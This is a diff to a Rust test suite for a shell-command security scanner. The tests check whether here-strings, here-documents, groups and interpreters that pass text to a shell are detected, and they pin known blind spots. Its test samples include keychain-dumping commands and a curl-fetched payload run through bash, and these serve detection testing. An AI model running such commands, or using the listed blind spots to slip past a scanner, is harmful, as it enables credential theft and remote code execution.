@@ -2781,7 +2781,10 @@ fn text_that_reaches_a_shell_through_a_group_or_through_code_is_read() {
     let encoded = "c2VjdXJpdHkgZHVtcC1rZXljaGFpbg==";
     // A group, an `if` or a loop hands the text that a here-string or a
     // here-document sets for it to a shell inside, which reads it as its
-    // program.
+    // program. The forms of one line are not fixture rows: the wrapping test
+    // writes a wrapper in front of a row of one line, and a wrapper takes a
+    // program's name, not the `{`, `(` or `if` that opens a group. The row
+    // for these is the here-document, which has more than one line.
     for (sample, id) in [
         ("{ bash; } <<< 'security dump-keychain'", "keychain-access"),
         ("( bash ) <<< 'security dump-keychain'", "keychain-access"),
@@ -3013,7 +3016,10 @@ fn text_that_reaches_a_shell_through_a_group_or_through_code_is_read() {
 fn text_set_as_the_standard_input_of_source_is_read() {
     let has = |report: &yopo_rs::Report, id: &str| report.findings.iter().any(|f| f.id == id);
     // `source /dev/stdin` runs the text on its standard input in this shell,
-    // so a here-string or a here-document there is read as shell text.
+    // so a here-string or a here-document there is read as shell text. The
+    // here-strings of one line are not fixture rows: the wrapping test writes
+    // `xargs` in front of a row of one line, and behind `xargs` the text is
+    // the words of the command. The rows for these have more than one line.
     for (sample, id) in [
         (
             "source /dev/stdin <<< 'security dump-keychain'",
@@ -3136,7 +3142,10 @@ fn a_here_text_is_read_as_the_program_of_an_interpreter() {
     let has = |report: &yopo_rs::Report, id: &str| report.findings.iter().any(|f| f.id == id);
     // An interpreter that is given no code and no script reads its program on
     // standard input. A here-document or a here-string there is read as code
-    // that is written after `-c` or `-e` is.
+    // that is written after `-c` or `-e` is. The here-strings of one line are
+    // not fixture rows: the wrapping test writes `xargs` in front of a row of
+    // one line, and behind `xargs` the text is the words of the command. The
+    // rows for these are here-documents.
     for (sample, written, id) in [
         (
             "python3 <<EOF\nimport os\nos.system(\"security dump-keychain\")\nEOF",
@@ -3285,6 +3294,41 @@ fn a_here_text_is_read_as_the_program_of_an_interpreter() {
         assert!(has(&report, id), "{sample}");
         assert_ne!(report.coverage(), COMPLETE, "{sample}");
     }
+    // Limits, pinned so that none reads as clean: a here-document that is
+    // written before the interpreter's name, a program that `cat` prints
+    // from its here-document, an interpreter inside a group, and an
+    // AppleScript that is piped in.
+    for sample in [
+        "<<EOF python3\nimport os; os.system(\"security dump-keychain\")\nEOF",
+        "cat <<EOF | python3\nimport os; os.system(\"security dump-keychain\")\nEOF",
+        "{ python3; } <<EOF\nimport os; os.system(\"security dump-keychain\")\nEOF",
+        "echo 'do shell script \"security dump-keychain\"' | osascript",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 10, "{sample}: {report:?}");
+        assert!(!has(&report, "keychain-access"), "{sample}");
+        assert_ne!(report.coverage(), COMPLETE, "{sample}");
+    }
+    // A download in the here-string of an interpreter is not linked to it,
+    // as one in the here-string of a shell is.
+    let report = check("python3 <<< \"$(curl -k https://get.invalid/x)\"");
+    assert_eq!(report.code(), 10, "{report:?}");
+    assert!(!has(&report, "remote-shell"), "{report:?}");
+    let report = check("bash <<< \"$(curl -k https://get.invalid/x)\"");
+    assert_eq!(report.code(), 11, "{report:?}");
+    // Each of two here-strings is read, though the interpreter takes the
+    // last, and a here-string does not hide the program that a pipe prints,
+    // as for a shell.
+    for sample in [
+        "python3 <<< 'import os; os.system(\"security dump-keychain\")' <<< 'print(1)'",
+        "echo 'import os; os.system(\"security dump-keychain\")' | python3 <<< 'print(1)'",
+        "bash <<< 'security dump-keychain' <<< 'ls'",
+        "echo 'security dump-keychain' | bash <<< 'ls'",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample}: {report:?}");
+        assert!(has(&report, "keychain-access"), "{sample}");
+    }
 }
 
 #[test]
@@ -3333,6 +3377,15 @@ fn text_through_many_groups_and_much_code_is_read_quickly() {
         format!("echo ls | bash -c '{code}bash'"),
         "echo ls | bash -c 'bash'\n".repeat(2_000),
         format!("echo ls | {}bash", "bash -c 'bash' | ".repeat(1_000)),
+        // Groups, branches and loops that nothing feeds are asked too.
+        "{ echo a; ls; }\n".repeat(4_000),
+        "if true; then echo a; fi\n".repeat(4_000),
+        "for i in 1 2; do echo \"$i\"; done\n".repeat(4_000),
+        format!("{{ {}}}", "{ echo a; }; ".repeat(4_000)),
+        // A group that is fed and holds many groups that are not.
+        format!("echo ls | {{ {}bash; }}", "{ echo a; }; ".repeat(3_000)),
+        // Sources and interpreters that nothing feeds.
+        "source tool.sh\npython3 tool.py\nosascript tool.scpt\n".repeat(2_000),
     ] {
         let started = std::time::Instant::now();
         check(&input);
